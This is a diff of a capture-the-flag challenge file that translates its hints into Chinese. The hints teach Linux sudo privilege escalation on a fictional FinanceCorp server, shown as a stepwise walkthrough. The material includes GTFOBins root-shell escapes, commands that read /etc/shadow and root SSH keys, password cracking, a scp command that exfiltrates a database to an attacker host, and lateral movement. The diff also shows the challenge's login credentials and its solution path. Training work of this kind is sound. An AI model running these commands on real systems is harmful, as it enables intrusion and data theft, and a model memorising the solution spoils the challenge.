@@ -67,156 +67,156 @@ flag: "OCR{sud0_3sc}"
 
 hints:
   - text: |
-      **Privilege escalation fundamentals:**
+      **权限提升基础：**
 
-      **What is privilege escalation:**
-      - Gaining higher access than initially granted
-      - Standard user → root/administrator
-      - Critical for complete system compromise
-      - Often required to access sensitive data
+      **什么是权限提升：**
+      - 获取比最初授予更高的访问权限
+      - 标准用户 → root/管理员
+      - 对完整拿下系统至关重要
+      - 通常为访问敏感数据所必需
 
-      **Types of privilege escalation:**
+      **权限提升的类型：**
 
-      **Vertical escalation:**
-      - User → Root
-      - Limited privileges → Full privileges
-      - Standard account → Administrative account
+      **纵向提升：**
+      - 用户 → Root
+      - 有限权限 → 完整权限
+      - 标准账户 → 管理账户
 
-      **Horizontal escalation:**
-      - User A → User B (same privilege level)
-      - Access another user's data
-      - Impersonate different user
+      **横向提升：**
+      - 用户 A → 用户 B（相同权限级别）
+      - 访问另一用户的数据
+      - 冒充不同用户
 
-      **Common Linux privilege escalation vectors:**
+      **常见的 Linux 权限提升途径：**
 
-      **1. sudo misconfiguration (MOST COMMON):**
-      - User in sudo group
-      - Specific commands allowed
-      - NOPASSWD configuration
-      - Wildcard in sudo rules
-      - Dangerous binaries (vim, find, awk, etc.)
+      **1. sudo 配置错误（最常见）：**
+      - 用户在 sudo 组中
+      - 允许执行特定命令
+      - NOPASSWD 配置
+      - sudo 规则中的通配符
+      - 危险二进制文件（vim、find、awk 等）
 
-      **2. SUID binaries:**
-      - Programs that run as file owner
-      - If owner is root, runs with root privileges
-      - Find: `find / -perm -4000 2>/dev/null`
-      - Exploit: GTFOBins database
+      **2. SUID 二进制文件：**
+      - 以文件所有者身份运行的程序
+      - 若所有者是 root，则以 root 权限运行
+      - 查找：`find / -perm -4000 2>/dev/null`
+      - 利用：GTFOBins 数据库
 
-      **3. Kernel exploits:**
-      - Vulnerabilities in Linux kernel
-      - Version-specific
-      - Local privilege escalation
-      - Example: DirtyC0w, DirtyCred
+      **3. 内核漏洞：**
+      - Linux 内核中的漏洞
+      - 与版本相关
+      - 本地权限提升
+      - 示例：DirtyC0w、DirtyCred
 
-      **4. Writable files:**
-      - /etc/passwd (if writable, add root user)
-      - /etc/shadow (if writable, change root password)
-      - Cron jobs (if writable, execute as root)
-      - Service configuration files
+      **4. 可写文件：**
+      - /etc/passwd（若可写，添加 root 用户）
+      - /etc/shadow（若可写，修改 root 密码）
+      - Cron 任务（若可写，以 root 执行）
+      - 服务配置文件
 
-      **5. Cron jobs:**
-      - Scheduled tasks running as root
-      - Writable script executed by cron
-      - PATH hijacking in cron scripts
+      **5. Cron 任务：**
+      - 以 root 身份运行的计划任务
+      - 由 cron 执行的可写脚本
+      - cron 脚本中的 PATH 劫持
 
-      **6. Password reuse:**
-      - Same password for multiple accounts
-      - User password = root password
-      - Service account passwords
+      **6. 密码复用：**
+      - 多个账户使用同一密码
+      - 用户密码 = root 密码
+      - 服务账户密码
 
-      **7. Capabilities:**
-      - Fine-grained privileges
-      - Alternative to SUID
-      - Check: `getcap -r / 2>/dev/null`
+      **7. 能力（Capabilities）：**
+      - 细粒度权限
+      - SUID 的替代方案
+      - 检查：`getcap -r / 2>/dev/null`
 
-      **The sudo system:**
+      **sudo 系统：**
 
-      **What is sudo:**
+      **什么是 sudo：**
       - "Super User DO"
-      - Execute commands as another user (usually root)
-      - Configured in /etc/sudoers
-      - Logs all sudo usage
+      - 以另一用户（通常是 root）身份执行命令
+      - 在 /etc/sudoers 中配置
+      - 记录所有 sudo 使用情况
 
-      **Checking sudo privileges:**
+      **检查 sudo 权限：**
       ```bash
       sudo -l
       ```
-      - Lists what current user can run with sudo
-      - Shows allowed commands
-      - Indicates if password required
+      - 列出当前用户可以用 sudo 运行什么
+      - 显示允许的命令
+      - 指示是否需要密码
 
-      **sudo configurations:**
+      **sudo 配置：**
 
-      **Full access:**
+      **完全访问：**
       ```
       user ALL=(ALL:ALL) ALL
       ```
-      Means: user can run ALL commands as ALL users
+      含义：用户可以以所有用户身份运行所有命令
 
-      **Specific command:**
+      **特定命令：**
       ```
       user ALL=(root) /usr/bin/systemctl restart apache2
       ```
-      Means: Can only restart apache2 as root
+      含义：只能以 root 身份重启 apache2
 
-      **NOPASSWD:**
+      **NOPASSWD：**
       ```
       user ALL=(root) NOPASSWD: /usr/bin/vim
       ```
-      Means: Can run vim as root without entering password
+      含义：可以以 root 身份运行 vim 而无需输入密码
 
-      **Wildcard danger:**
+      **通配符的危险：**
       ```
       user ALL=(root) /usr/bin/find *
       ```
-      Means: Can run find with any arguments = privilege escalation
+      含义：可以带任意参数运行 find = 权限提升
 
-      **sudo abuse examples:**
+      **sudo 滥用示例：**
 
-      **vim/vi with sudo:**
+      **配合 sudo 使用 vim/vi：**
       ```bash
       sudo vim
       :!sh
       # Now root shell
       ```
 
-      **find with sudo:**
+      **配合 sudo 使用 find：**
       ```bash
       sudo find /etc -exec /bin/sh \;
       # Executes shell as root
       ```
 
-      **less/more with sudo:**
+      **配合 sudo 使用 less/more：**
       ```bash
       sudo less /etc/shadow
       !sh
       # Shell as root
       ```
 
-      **GTFOBins:**
-      - Database of Unix binary exploits
-      - Shows how to abuse binaries for privilege escalation
+      **GTFOBins：**
+      - Unix 二进制利用数据库
+      - 展示如何滥用二进制文件进行权限提升
       - https://gtfobins.github.io/
-      - Essential resource for penetration testing
+      - 渗透测试的必备资源
 
-      Privilege escalation is essential for complete system compromise.
+      权限提升是完整拿下系统的关键。
     unlock_after_minutes: 0
 
   - text: |
-      **Checking and using sudo privileges:**
+      **检查并使用 sudo 权限：**
 
-      **sudo -l command:**
+      **sudo -l 命令：**
       ```bash
       $ sudo -l
       [sudo] password for user:
       ```
-      - Shows what user can run with sudo
-      - May require user's password
-      - Lists allowed commands and configurations
+      - 显示用户可以用 sudo 运行什么
+      - 可能需要用户密码
+      - 列出允许的命令与配置
 
-      **Example outputs:**
+      **示例输出：**
 
-      **Full sudo access:**
+      **完全 sudo 访问：**
       ```bash
       $ sudo -l
       [sudo] password for backup:
@@ -224,24 +224,24 @@ hints:
       User backup may run the following commands on fin-backup-01:
           (ALL : ALL) ALL
       ```
-      **Meaning:**
-      - Can run any command as any user
-      - Requires password
-      - Direct path to root: `sudo su -`
+      **含义：**
+      - 可以以任意用户身份运行任意命令
+      - 需要密码
+      - 直接通向 root 的路径：`sudo su -`
 
-      **Specific command with NOPASSWD:**
+      **带 NOPASSWD 的特定命令：**
       ```bash
       $ sudo -l
 
       User backup may run the following commands on fin-backup-01:
           (root) NOPASSWD: /usr/bin/cat
       ```
-      **Meaning:**
-      - Can run cat as root without password
-      - Can read any file: `sudo cat /etc/shadow`
-      - Can read root-only files
+      **含义：**
+      - 可以以 root 身份无密码运行 cat
+      - 可以读取任意文件：`sudo cat /etc/shadow`
+      - 可以读取仅 root 可读的文件
 
-      **Multiple commands:**
+      **多个命令：**
       ```bash
       $ sudo -l
 
@@ -250,30 +250,30 @@ hints:
           (root) NOPASSWD: /bin/ls
           (root) /usr/bin/vim
       ```
-      **Meaning:**
-      - cat and ls without password
-      - vim with password
-      - vim = shell escape possible
+      **含义：**
+      - cat 与 ls 无需密码
+      - vim 需要密码
+      - vim = 可能逃逸出 shell
 
-      **No sudo privileges:**
+      **无 sudo 权限：**
       ```bash
       $ sudo -l
 
       Sorry, user backup may not run sudo on fin-backup-01.
       ```
-      **Meaning:**
-      - No sudo access
-      - Must find other privilege escalation vectors
+      **含义：**
+      - 无 sudo 访问权限
+      - 必须寻找其他权限提升途径
 
-      **Using sudo:**
+      **使用 sudo：**
 
-      **Run command as root:**
+      **以 root 身份运行命令：**
       ```bash
       $ sudo command
       [sudo] password for user:
       ```
 
-      **Run specific commands:**
+      **运行特定命令：**
       ```bash
       # Read root-only file
       $ sudo cat /etc/shadow
@@ -290,15 +290,15 @@ hints:
       $ sudo -i
       ```
 
-      **Run without password (if NOPASSWD):**
+      **无密码运行（若配置了 NOPASSWD）：**
       ```bash
       $ sudo cat /root/flag.txt
       # No password prompt, executes immediately
       ```
 
-      **Exploiting sudo permissions:**
+      **利用 sudo 权限：**
 
-      **If allowed: vim, vi, nano, emacs**
+      **若允许：vim、vi、nano、emacs**
       ```bash
       $ sudo vim
       :!sh
@@ -307,27 +307,27 @@ hints:
       # Now running shell as root
       ```
 
-      **If allowed: find**
+      **若允许：find**
       ```bash
       $ sudo find /etc -exec /bin/sh \;
       # Executes shell as root
       ```
 
-      **If allowed: less, more**
+      **若允许：less、more**
       ```bash
       $ sudo less /etc/shadow
       !sh
       # Shell as root from within less
       ```
 
-      **If allowed: cat (read any file)**
+      **若允许：cat（读取任意文件）**
       ```bash
       $ sudo cat /etc/shadow
       $ sudo cat /root/.ssh/id_rsa
       $ sudo cat /root/flag.txt
       ```
 
-      **If allowed: cp (copy files)**
+      **若允许：cp（复制文件）**
       ```bash
       # Copy SSH key to gain access
       $ sudo cp /root/.ssh/id_rsa /tmp/
@@ -335,36 +335,36 @@ hints:
       $ cat /tmp/id_rsa
       ```
 
-      **If allowed: tar**
+      **若允许：tar**
       ```bash
       $ sudo tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh
       # Shell as root
       ```
 
-      **Reading sudo configuration:**
+      **读取 sudo 配置：**
       ```bash
       $ sudo cat /etc/sudoers
       # If allowed, shows complete sudo configuration
       ```
 
-      **Privilege escalation workflow:**
+      **权限提升工作流程：**
 
-      **Step 1: Check sudo permissions**
+      **第 1 步：检查 sudo 权限**
       ```bash
       $ sudo -l
       ```
 
-      **Step 2: Identify exploitable commands**
-      - Check GTFOBins for exploitation method
-      - Look for shell escape sequences
-      - Identify file read capabilities
+      **第 2 步：识别可利用的命令**
+      - 在 GTFOBins 中查找利用方法
+      - 寻找逃逸出 shell 的序列
+      - 识别文件读取能力
 
-      **Step 3: Exploit**
-      - Use allowed command to escalate
-      - Read sensitive files
-      - Gain root shell
+      **第 3 步：利用**
+      - 使用允许的命令提升权限
+      - 读取敏感文件
+      - 获取 root shell
 
-      **Step 4: Verify root access**
+      **第 4 步：验证 root 访问**
       ```bash
       # whoami
       root
@@ -372,42 +372,42 @@ hints:
       uid=0(root) gid=0(root) groups=0(root)
       ```
 
-      sudo permissions are the most common privilege escalation vector in Linux.
+      sudo 权限是 Linux 中最常见的权限提升途径。
     unlock_after_minutes: 5
 
   - text: |
-      **Exploiting common sudo configurations:**
+      **利用常见的 sudo 配置：**
 
-      **Scenario 1: Full sudo access**
+      **场景 1：完全 sudo 访问**
 
-      **Configuration:**
+      **配置：**
       ```
       user ALL=(ALL:ALL) ALL
       ```
 
-      **Exploitation:**
+      **利用：**
       ```bash
       $ sudo su -
       [sudo] password for user: [enter user password]
       # root@server:~#
       ```
-      **Result:** Full root access
+      **结果：** 完整的 root 访问
 
-      **Alternative:**
+      **替代方案：**
       ```bash
       $ sudo -i
       $ sudo /bin/bash
       $ sudo sh
       ```
 
-      **Scenario 2: cat with sudo**
+      **场景 2：配合 sudo 使用 cat**
 
-      **Configuration:**
+      **配置：**
       ```
       user ALL=(root) NOPASSWD: /usr/bin/cat
       ```
 
-      **Exploitation:**
+      **利用：**
       ```bash
       # Read any file as root
       $ sudo cat /etc/shadow
@@ -416,20 +416,20 @@ hints:
       $ sudo cat /etc/sudoers
       ```
 
-      **Result:** Can read any file, including:
-      - Password hashes (/etc/shadow)
-      - Root SSH keys
-      - Sensitive files
-      - Configuration files
+      **结果：** 可以读取任意文件，包括：
+      - 密码哈希（/etc/shadow）
+      - Root SSH 密钥
+      - 敏感文件
+      - 配置文件
 
-      **Scenario 3: vim with sudo**
+      **场景 3：配合 sudo 使用 vim**
 
-      **Configuration:**
+      **配置：**
       ```
       user ALL=(root) NOPASSWD: /usr/bin/vim
       ```
 
-      **Exploitation:**
+      **利用：**
       ```bash
       $ sudo vim
       # In vim:
@@ -441,39 +441,39 @@ hints:
       :shell
       ```
 
-      **Result:** Root shell
+      **结果：** Root shell
 
-      **Or open privileged file:**
+      **或者打开特权文件：**
       ```bash
       $ sudo vim /etc/shadow
       # Edit password hashes
       # Change root password
       ```
 
-      **Scenario 4: find with sudo**
+      **场景 4：配合 sudo 使用 find**
 
-      **Configuration:**
+      **配置：**
       ```
       user ALL=(root) NOPASSWD: /usr/bin/find
       ```
 
-      **Exploitation:**
+      **利用：**
       ```bash
       $ sudo find /etc -exec /bin/sh \;
       # or
       $ sudo find /etc -exec /bin/bash -p \;
       ```
 
-      **Result:** Root shell
+      **结果：** Root shell
 
-      **Scenario 5: less/more with sudo**
+      **场景 5：配合 sudo 使用 less/more**
 
-      **Configuration:**
+      **配置：**
       ```
       user ALL=(root) NOPASSWD: /usr/bin/less
       ```
 
-      **Exploitation:**
+      **利用：**
       ```bash
       $ sudo less /etc/shadow
       # Inside less, press:
@@ -482,22 +482,22 @@ hints:
       !/bin/bash
       ```
 
-      **Result:** Root shell from less
+      **结果：** 从 less 中获得 root shell
 
-      **Or just read sensitive files:**
+      **或者仅读取敏感文件：**
       ```bash
       $ sudo less /etc/shadow
       $ sudo less /root/.ssh/id_rsa
       ```
 
-      **Scenario 6: cp with sudo**
+      **场景 6：配合 sudo 使用 cp**
 
-      **Configuration:**
+      **配置：**
       ```
       user ALL=(root) NOPASSWD: /bin/cp
       ```
 
-      **Exploitation:**
+      **利用：**
       ```bash
       # Copy sensitive files to readable location
       $ sudo cp /etc/shadow /tmp/shadow
@@ -513,28 +513,28 @@ hints:
       # Root now has no password
       ```
 
-      **Scenario 7: tar with sudo**
+      **场景 7：配合 sudo 使用 tar**
 
-      **Configuration:**
+      **配置：**
       ```
       user ALL=(root) NOPASSWD: /bin/tar
       ```
 
-      **Exploitation:**
+      **利用：**
       ```bash
       $ sudo tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh
       ```
 
-      **Result:** Root shell
+      **结果：** Root shell
 
-      **Scenario 8: systemctl with sudo**
+      **场景 8：配合 sudo 使用 systemctl**
 
-      **Configuration:**
+      **配置：**
       ```
       user ALL=(root) NOPASSWD: /bin/systemctl
       ```
 
-      **Exploitation:**
+      **利用：**
       ```bash
       # Create malicious service
       $ cat > /tmp/evil.service << EOF
@@ -550,41 +550,41 @@ hints:
       $ cat /tmp/flag
       ```
 
-      **Common sudo privilege escalation commands:**
+      **常见的 sudo 权限提升命令：**
 
-      **File viewers/editors:**
-      - vim, vi, nano, emacs → Shell escape
-      - less, more → Shell escape
-      - man → Shell escape
+      **文件查看/编辑工具：**
+      - vim、vi、nano、emacs → 逃逸出 shell
+      - less、more → 逃逸出 shell
+      - man → 逃逸出 shell
 
-      **File operations:**
-      - cat → Read any file
-      - cp → Copy sensitive files or overwrite system files
-      - mv → Move/rename files
-      - chmod → Change file permissions
-      - chown → Change file ownership
+      **文件操作：**
+      - cat → 读取任意文件
+      - cp → 复制敏感文件或覆盖系统文件
+      - mv → 移动/重命名文件
+      - chmod → 修改文件权限
+      - chown → 修改文件所有者
 
-      **Utilities:**
-      - find → Execute commands
-      - tar → Command execution
-      - zip → Command execution
-      - git → Shell escape
-      - awk → Command execution
-      - sed → File manipulation
+      **实用工具：**
+      - find → 执行命令
+      - tar → 执行命令
+      - zip → 执行命令
+      - git → 逃逸出 shell
+      - awk → 执行命令
+      - sed → 文件操作
 
-      **GTFOBins reference:**
-      - vim: `sudo vim -c ':!/bin/sh'`
-      - find: `sudo find . -exec /bin/sh \; -quit`
-      - awk: `sudo awk 'BEGIN {system("/bin/sh")}'`
-      - less: `sudo less /etc/hosts` then `!sh`
+      **GTFOBins 参考：**
+      - vim：`sudo vim -c ':!/bin/sh'`
+      - find：`sudo find . -exec /bin/sh \; -quit`
+      - awk：`sudo awk 'BEGIN {system("/bin/sh")}'`
+      - less：`sudo less /etc/hosts` 然后 `!sh`
 
-      Understanding sudo configurations enables privilege escalation exploitation.
+      理解 sudo 配置才能利用权限提升。
     unlock_after_minutes: 10
 
   - text: |
-      **Privilege escalation workflow for penetration testing:**
+      **渗透测试的权限提升工作流程：**
 
-      **Step 1: Initial enumeration**
+      **第 1 步：初始枚举**
       ```bash
       $ whoami
       backup
@@ -596,7 +596,7 @@ hints:
       backup
       ```
 
-      **Step 2: Check sudo privileges**
+      **第 2 步：检查 sudo 权限**
       ```bash
       $ sudo -l
       [sudo] password for backup: [enter password]
@@ -606,12 +606,12 @@ hints:
           (root) NOPASSWD: /bin/ls
       ```
 
-      **Step 3: Identify exploitation opportunity**
-      - Can run cat as root without password
-      - Can read any file on the system
-      - Target: root-owned sensitive files
+      **第 3 步：识别利用机会**
+      - 可以以 root 身份无密码运行 cat
+      - 可以读取系统上的任意文件
+      - 目标：root 拥有的敏感文件
 
-      **Step 4: Exploit**
+      **第 4 步：利用**
       ```bash
       # Read root directory
       $ sudo ls -la /root
@@ -635,15 +635,15 @@ hints:
       root:$6$salt$hash...:18000:0:99999:7:::
       ```
 
-      **Step 5: Document findings**
-      - Sudo permissions identified
-      - Exploitation method used
-      - Files accessed
-      - Potential for further exploitation
+      **第 5 步：记录发现**
+      - 已识别的 sudo 权限
+      - 使用的利用方法
+      - 访问的文件
+      - 进一步利用的可能性
 
-      **For FinanceCorp assessment:**
+      **针对 FinanceCorp 的评估：**
 
-      **After authentication:**
+      **认证之后：**
       ```bash
       $ ssh backup@<target>
       [authenticate with Backup2024#]
@@ -653,13 +653,13 @@ hints:
       [view allowed commands]
       ```
 
-      **Look for:**
-      - What commands can be run as root?
-      - Is NOPASSWD configured?
-      - Can any command read files?
-      - Shell escape possibilities?
+      **要寻找什么：**
+      - 哪些命令可以以 root 身份运行？
+      - 是否配置了 NOPASSWD？
+      - 是否有命令可以读取文件？
+      - 是否可以逃逸出 shell？
 
-      **Common targets with sudo cat:**
+      **配合 sudo cat 的常见目标：**
       ```bash
       # Root files
       sudo ls -la /root
@@ -679,7 +679,7 @@ hints:
       sudo cat /etc/mysql/debian.cnf
       ```
 
-      **If you get shell escape capability:**
+      **若获得逃逸 shell 的能力：**
       ```bash
       $ sudo vim
       :!sh
@@ -687,36 +687,36 @@ hints:
       uid=0(root) gid=0(root) groups=0(root)
       ```
 
-      sudo privilege abuse is the primary privilege escalation vector in most systems.
+      滥用 sudo 权限是大多数系统中最主要的权限提升途径。
     unlock_after_minutes: 15
 
   - text: |
-      To escalate privileges on FinanceCorp's server:
+      在 FinanceCorp 的服务器上提升权限：
 
-      **Step 1: Authenticate**
+      **第 1 步：认证**
       ```bash
       ssh backup@<target>
       ```
-      - Username: `backup`
-      - Password: `Backup2024#`
+      - 用户名：`backup`
+      - 密码：`Backup2024#`
 
-      **Step 2: Check sudo privileges**
+      **第 2 步：检查 sudo 权限**
       ```bash
       sudo -l
       ```
-      - Enter password: `Backup2024#`
-      - Review allowed commands
+      - 输入密码：`Backup2024#`
+      - 审阅允许的命令
 
-      **Step 3: Identify what you can do**
-      Look for commands like:
-      - cat (read files)
-      - vim/vi/nano (shell escape)
-      - find (command execution)
-      - less/more (shell escape)
+      **第 3 步：识别你能做什么**
+      寻找如下命令：
+      - cat（读取文件）
+      - vim/vi/nano（逃逸出 shell）
+      - find（执行命令）
+      - less/more（逃逸出 shell）
 
-      **Step 4: Exploit sudo permissions**
+      **第 4 步：利用 sudo 权限**
 
-      **If cat is allowed:**
+      **若允许 cat：**
       ```bash
       # List root directory
       sudo ls -la /root
@@ -726,35 +726,35 @@ hints:
       sudo cat /root/.bash_history
       ```
 
-      **If vim is allowed:**
+      **若允许 vim：**
       ```bash
       sudo vim
       :!sh
       # Root shell
       ```
 
-      **If find is allowed:**
+      **若允许 find：**
       ```bash
       sudo find /etc -exec /bin/sh \;
       # Root shell
       ```
 
-      **Step 5: Look for the flag**
+      **第 5 步：寻找 Flag**
 
-      **Common flag locations with sudo:**
+      **配合 sudo 的常见 Flag 位置：**
       ```bash
       sudo cat /root/flag.txt
       sudo cat /root/.flag
       sudo ls -la /root
       ```
 
-      **Important:**
-      - Use `sudo -l` to see what's allowed
-      - Flag is accessible via sudo permissions
-      - May be in /root/ directory
-      - Requires using sudo to access
+      **重要：**
+      - 用 `sudo -l` 查看允许什么
+      - Flag 可通过 sudo 权限访问
+      - 可能位于 /root/ 目录
+      - 需要使用 sudo 才能访问
 
-      **Quick workflow:**
+      **快速工作流程：**
       ```bash
       # Check permissions
       sudo -l
@@ -766,11 +766,11 @@ hints:
       sudo cat /root/flag.txt
       ```
 
-      The flag is accessible using sudo privileges to read root-owned files.
+      Flag 可通过 sudo 权限读取 root 拥有的文件来访问。
     unlock_after_minutes: 20
 
   - text: |
-      Successful SSH authentication and privilege escalation:
+      成功完成 SSH 认证与权限提升：
 
       ```bash
       $ ssh backup@<target_ip>
@@ -912,17 +912,17 @@ hints:
       backup@fin-backup-01:~$
       ```
 
-      **Flag location: /root/flag.txt**
-      - **File**: `/root/flag.txt`
-      - **Access method**: `sudo cat /root/flag.txt`
-      - **Flag**: `OCR{...}`
-      - **Privilege required**: sudo cat permission
+      **Flag 位置：/root/flag.txt**
+      - **文件**：`/root/flag.txt`
+      - **访问方式**：`sudo cat /root/flag.txt`
+      - **Flag**：`OCR{...}`
+      - **所需权限**：sudo cat 权限
 
-      **Critical security findings:**
+      **关键安全发现：**
 
-      **1. sudo permissions with NOPASSWD (HIGH):**
+      **1. 带 NOPASSWD 的 sudo 权限（高）：**
 
-      **Configuration:**
+      **配置：**
       ```
       User backup may run the following commands on fin-backup-01:
           (root) NOPASSWD: /usr/bin/cat
@@ -930,36 +930,36 @@ hints:
           (root) /usr/bin/tar
       ```
 
-      **Security impact:**
-      - Can read ANY file as root (cat)
-      - Can list ANY directory as root (ls)
-      - Can execute tar as root (with password)
-      - No password required for cat and ls
-      - Complete information disclosure
+      **安全影响：**
+      - 可以以 root 身份读取任意文件（cat）
+      - 可以以 root 身份列出任意目录（ls）
+      - 可以以 root 身份执行 tar（需要密码）
+      - cat 与 ls 无需密码
+      - 完整的信息泄露
 
-      **2. Password hashes accessible (CRITICAL):**
+      **2. 密码哈希可访问（关键）：**
 
-      **via sudo cat /etc/shadow:**
-      - All user password hashes readable
-      - Can attempt offline cracking
-      - Includes root, jmitchell, webadmin, developer, sysadmin
-      - $6$ = SHA-512 (strong but crackable with weak passwords)
+      **通过 sudo cat /etc/shadow：**
+      - 所有用户的密码哈希可读
+      - 可尝试离线破解
+      - 包括 root、jmitchell、webadmin、developer、sysadmin
+      - $6$ = SHA-512（强度高，但弱密码仍可破解）
 
-      **Exploitation:**
+      **利用：**
       ```bash
       $ sudo cat /etc/shadow > /tmp/shadow
       $ john /tmp/shadow --wordlist=rockyou.txt
       # Crack passwords offline
       ```
 
-      **3. Root SSH private key accessible (CRITICAL):**
+      **3. Root SSH 私钥可访问（关键）：**
 
-      **via sudo cat /root/.ssh/id_rsa:**
-      - Complete root SSH private key disclosed
-      - Can use to SSH as root to other systems
-      - authorized_keys shows root has access from fin-admin-01
+      **通过 sudo cat /root/.ssh/id_rsa：**
+      - 完整的 root SSH 私钥被泄露
+      - 可用于以 root 身份 SSH 到其他系统
+      - authorized_keys 显示 root 可从 fin-admin-01 访问
 
-      **Exploitation:**
+      **利用：**
       ```bash
       $ sudo cat /root/.ssh/id_rsa > /tmp/root_key
       $ chmod 600 /tmp/root_key
@@ -967,61 +967,61 @@ hints:
       # Root access to other systems
       ```
 
-      **4. Root command history readable (MEDIUM):**
+      **4. Root 命令历史可读（中）：**
 
-      **via sudo cat /root/.bash_history:**
-      - Reveals root's activities
-      - Shows database operations (MySQL)
-      - Reveals backup procedures
-      - Shows root accessed /etc/shadow
-      - Shows sudo configuration edits
+      **通过 sudo cat /root/.bash_history：**
+      - 揭示 root 的活动
+      - 显示数据库操作（MySQL）
+      - 揭示备份流程
+      - 显示 root 访问过 /etc/shadow
+      - 显示 sudo 配置编辑
 
-      **Intelligence gathered:**
-      - Root uses MySQL with interactive password
-      - Backup scripts location: /root/scripts
-      - Sudoers file edited recently
-      - System administration patterns
+      **收集到的情报：**
+      - Root 使用 MySQL 与交互式密码
+      - 备份脚本位置：/root/scripts
+      - Sudoers 文件最近被编辑
+      - 系统管理规律
 
-      **5. Backup information accessible (MEDIUM):**
+      **5. 备份信息可访问（中）：**
 
-      **Complete backup intelligence:**
-      - Backup schedule and retention
-      - Backup server: 10.10.10.120 (backup-remote.financecorp.local)
-      - Daily backups at 02:00 AM
-      - Backup includes MySQL databases (1.8 GB of sensitive data)
-      - Backup location: /var/backups/financecorp/
+      **完整的备份情报：**
+      - 备份计划与保留策略
+      - 备份服务器：10.10.10.120（backup-remote.financecorp.local）
+      - 每日备份于 02:00 AM
+      - 备份包含 MySQL 数据库（1.8 GB 敏感数据）
+      - 备份位置：/var/backups/financecorp/
 
-      **6. Database backups readable (CRITICAL):**
+      **6. 数据库备份可读（关键）：**
 
-      **via sudo ls /root/backups/:**
-      - Daily MySQL dumps available
-      - 500+ MB each (complete database dumps)
-      - Three days of backups present
-      - Potentially contains all application data
+      **通过 sudo ls /root/backups/：**
+      - 每日 MySQL 转储可用
+      - 每个 500+ MB（完整数据库转储）
+      - 存在三天的备份
+      - 可能包含所有应用数据
 
-      **Exploitation:**
+      **利用：**
       ```bash
       $ sudo cat /root/backups/mysql-backup-2025-01-04.sql > /tmp/db.sql
       # Extract database dump
       # Contains all user data, credentials, financial records
       ```
 
-      **Complete attack chain:**
+      **完整攻击链：**
 
-      **Step 1: Initial access**
-      - SSH as backup:Backup2024#
+      **第 1 步：初始访问**
+      - 以 backup:Backup2024# 进行 SSH
 
-      **Step 2: Privilege enumeration**
-      - sudo -l reveals cat/ls with NOPASSWD
+      **第 2 步：权限枚举**
+      - sudo -l 揭示 cat/ls 带 NOPASSWD
 
-      **Step 3: Information gathering**
+      **第 3 步：信息收集**
       ```bash
       sudo cat /etc/shadow          # Password hashes
       sudo cat /root/.ssh/id_rsa    # Root SSH key
       sudo ls /root/backups          # Database backups
       ```
 
-      **Step 4: Credential harvesting**
+      **第 4 步：凭据收集**
       ```bash
       # Extract and crack passwords
       sudo cat /etc/shadow > /tmp/shadow
@@ -1032,7 +1032,7 @@ hints:
       chmod 600 /tmp/root_key
       ```
 
-      **Step 5: Database exfiltration**
+      **第 5 步：数据库外传**
       ```bash
       # Copy database dump
       sudo cat /root/backups/mysql-backup-2025-01-04.sql > /tmp/database.sql
@@ -1040,7 +1040,7 @@ hints:
       scp /tmp/database.sql attacker@external:~/
       ```
 
-      **Step 6: Lateral movement**
+      **第 6 步：横向移动**
       ```bash
       # Use root SSH key on other systems
       ssh -i /tmp/root_key root@10.10.10.100  # Database server
@@ -1048,7 +1048,7 @@ hints:
       ssh -i /tmp/root_key root@10.10.10.120  # Remote backup
       ```
 
-      **Step 7: Privilege escalation (if needed)**
+      **第 7 步：权限提升（若需要）**
       ```bash
       # tar can be exploited for root shell
       $ sudo tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh
@@ -1056,58 +1056,58 @@ hints:
       uid=0(root) gid=0(root) groups=0(root)
       ```
 
-      **Professional penetration testing report:**
+      **专业渗透测试报告：**
 
-      **FINDING: sudo cat Permission Allows Complete Information Disclosure**
-      - Severity: CRITICAL
-      - User: backup
-      - Permission: (root) NOPASSWD: /usr/bin/cat
-      - Impact: Can read ANY file on system including /etc/shadow, SSH keys, database dumps
-      - Proof: Successfully read /etc/shadow, root SSH key, database backups
-      - Recommendation: Remove cat from sudo permissions, use specific backup scripts with limited scope
+      **发现：sudo cat 权限允许完整信息泄露**
+      - 严重性：关键
+      - 用户：backup
+      - 权限：(root) NOPASSWD: /usr/bin/cat
+      - 影响：可以读取系统上任意文件，包括 /etc/shadow、SSH 密钥、数据库转储
+      - 证据：成功读取 /etc/shadow、root SSH 密钥、数据库备份
+      - 建议：从 sudo 权限中移除 cat，使用受限范围的具体备份脚本
 
-      **FINDING: Root SSH Private Key Disclosure**
-      - Severity: CRITICAL
-      - File: /root/.ssh/id_rsa
-      - Access: sudo cat /root/.ssh/id_rsa
-      - Impact: Root access to multiple systems, lateral movement across infrastructure
-      - Recommendation: Rotate SSH keys, restrict sudo permissions, implement SSH certificates
+      **发现：Root SSH 私钥泄露**
+      - 严重性：关键
+      - 文件：/root/.ssh/id_rsa
+      - 访问：sudo cat /root/.ssh/id_rsa
+      - 影响：对多系统的 root 访问，可跨基础设施横向移动
+      - 建议：轮换 SSH 密钥，限制 sudo 权限，实施 SSH 证书
 
-      **FINDING: Password Hash Exposure**
-      - Severity: CRITICAL
-      - File: /etc/shadow
-      - Access: sudo cat /etc/shadow
-      - Impact: All user passwords vulnerable to offline cracking
-      - Recommendation: Remove cat permission, implement stronger password policy, MFA
+      **发现：密码哈希暴露**
+      - 严重性：关键
+      - 文件：/etc/shadow
+      - 访问：sudo cat /etc/shadow
+      - 影响：所有用户密码易受离线破解
+      - 建议：移除 cat 权限，实施更强的密码策略、MFA
 
-      **FINDING: Database Backup Exposure**
-      - Severity: CRITICAL
-      - Location: /root/backups/
-      - Size: 500+ MB per day (all application data)
-      - Impact: Complete database exfiltration, customer data breach
-      - Recommendation: Encrypt backups, restrict access, move to secure backup system
+      **发现：数据库备份暴露**
+      - 严重性：关键
+      - 位置：/root/backups/
+      - 大小：每天 500+ MB（所有应用数据）
+      - 影响：完整数据库外传、客户数据泄露
+      - 建议：加密备份、限制访问、迁移到安全的备份系统
 
-      **FINDING: tar with sudo (Privilege Escalation)**
-      - Severity: HIGH
-      - Permission: (root) /usr/bin/tar (requires password)
-      - Exploitation: GTFOBins tar shell escape
-      - Impact: Direct path to root shell
-      - Recommendation: Remove tar from sudo, use dedicated backup user/scripts
+      **发现：配合 sudo 使用 tar（权限提升）**
+      - 严重性：高
+      - 权限：(root) /usr/bin/tar（需要密码）
+      - 利用：GTFOBins tar 逃逸
